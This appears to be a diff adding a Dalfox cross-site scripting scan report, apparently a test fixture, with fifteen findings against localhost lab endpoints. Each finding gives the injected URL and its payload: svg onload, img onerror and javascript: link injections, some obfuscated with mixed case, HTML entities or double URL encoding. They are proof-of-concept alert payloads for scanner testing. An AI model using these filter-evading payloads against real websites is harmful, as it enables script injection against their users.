@@ -1,0 +1,138 @@
+Dalfox
+==================================================
+
+ #1
+: V
+URL: http://localhost:7000/xss/dom/domwrite?in=%3Balert%281%29%3B
+: 
+Payload: 
+: High
+: 
+--------------------------------------------------
+
+ #2
+: V
+URL: http://localhost:7000/xss/dom/domwrite?in=%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%601%60%3E
+: 
+Payload: 
+: High
+: 
+--------------------------------------------------
+
+ #3
+: R
+URL: http://localhost:7000/xss/reflect/basic?in=2change%22%3E%3Ca+href%3Djavas%26%2399%3Bript%3Aalert%281%29%2Fclass%3Ddalfox%3Eclick
+: in
+Payload: "><a href=javas&#99;ript:alert(1)/class=dalfox>click
+: Medium
+: 1 line:  2change"><a href=javas&#99;ript:alert(1)/class=dalfox>click
+--------------------------------------------------
+
+ #4
+: R
+URL: http://localhost:7000/xss/reflect/basic?in=2change%27%22%3E%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%60%60%3E
+: in
+Payload: '"><img/src/onerror=.1|alert``>
+: Medium
+: 1 line:  2change'"><img/src/onerror=.1|alert``>
+--------------------------------------------------
+
+ #5
+: R
+URL: http://localhost:7000/xss/reflect/basic?in=2change%22%3E%3CiFrAme%2Fsrc%3DjaVascRipt%3Aalert%281%29%3E%3C%2FiFramE%3E
+: in
+Payload: "><iFrAme/src=jaVascRipt:alert(1)></iFramE>
+: Medium
+: 1 line:  2change"><iFrAme/src=jaVascRipt:alert(1)></iFramE>
+--------------------------------------------------
+
+ #6
+: V
+URL: http://localhost:7000/xss/reflect/basic?in=2change%22%3E%3CSvG%2Fonload%3Dalert%281%29+id%3Ddalfox%3E
+: in
+Payload: "><SvG/onload=alert(1) id=dalfox>
+: High
+: 1 line:  2change"><SvG/onload=alert(1) id=dalfox>
+--------------------------------------------------
+
+ #7
+: V
+URL: http://localhost:7000/xss/reflect/doubq1?in=change_me2%2522%253E%253C%2553%2576%2547%252F%256F%256E%256C%256F%2561%2564%253D%2561%256C%2565%2572%2574%2528%2531%2529%2520%2569%2564%253D%2564%2561%256C%2566%256F%2578%253E
+: in
+Payload: "><SvG/onload=alert(1) id=dalfox>
+: High
+: 6 line:  quot; is: change_me2"><SvG/onload=alert(1) id=dalfox>
+--------------------------------------------------
+
+ #8
+: V
+URL: http://localhost:7000/xss/reflect/onmouseover_unquoted?in=changeme5%27%22%3E%3Csvg%2Fclass%3Ddalfox+onload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f
+: in
+Payload: '"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f
+: High
+: 
+--------------------------------------------------
+
+ #9
+: R
+URL: http://localhost:7000/xss/reflect/onmouseover?in=changeme4%22%3Easd
+: in
+Payload: ">asd
+: Medium
+: 7 line:  put value="changeme4">asd" name="in" size="40"><BR>
+--------------------------------------------------
+
+ #10
+: V
+URL: http://localhost:7000/xss/reflect/onmouseover?in=changeme4%27%22%3E%3Csvg%2Fclass%3Ddalfox+onload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f
+: in
+Payload: '"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f
+: High
+: 7 line:  put value="changeme4'"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#
+--------------------------------------------------
+
+ #11
+: V
+URL: http://localhost:7000/xss/reflect/onmouseover_div_unquoted?in=changeme6%27%22%3E%3Csvg%2Fclass%3Ddalfox+onload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f
+: in
+Payload: '"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f
+: High
+: 
+--------------------------------------------------
+
+ #12
+: R
+URL: http://localhost:7000/xss/reflect/full1?in=change_me%27%3E%3Ca+href%3Djavas%26%2399%3Bript%3Aalert%281%29%2Fclass%3Ddalfox%3Eclick
+: in
+Payload: '><a href=javas&#99;ript:alert(1)/class=dalfox>click
+: Medium
+: 6 line:  &quot; is: change_me'><a href=javas&#99;ript:alert(1)/class=dalfox>click
+--------------------------------------------------
+
+ #13
+: R
+URL: http://localhost:7000/xss/reflect/full1?in=change_me%27%22%3E%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%60%60%3E
+: in
+Payload: '"><img/src/onerror=.1|alert``>
+: Medium
+: 6 line:  &quot; is: change_me'"><img/src/onerror=.1|alert``>
+--------------------------------------------------
+
+ #14
+: R
+URL: http://localhost:7000/xss/reflect/full1?in=change_me%22%3Easd
+: in
+Payload: ">asd
+: Medium
+: 6 line:  &quot; is: change_me">asd
+--------------------------------------------------
+
+ #15
+: V
+URL: http://localhost:7000/xss/reflect/full1?in=change_me%22%3E%3Csvg%2FOnLoad%3D%22%60%24%7Bprompt%60%60%7D%60%22+class%3Ddalfox%3E
+: in
+Payload: "><svg/OnLoad="`${prompt``}`" class=dalfox>
+: High
+: 6 line:  &quot; is: change_me"><svg/OnLoad="`${prompt``}`" class=dalfox>
+--------------------------------------------------
+
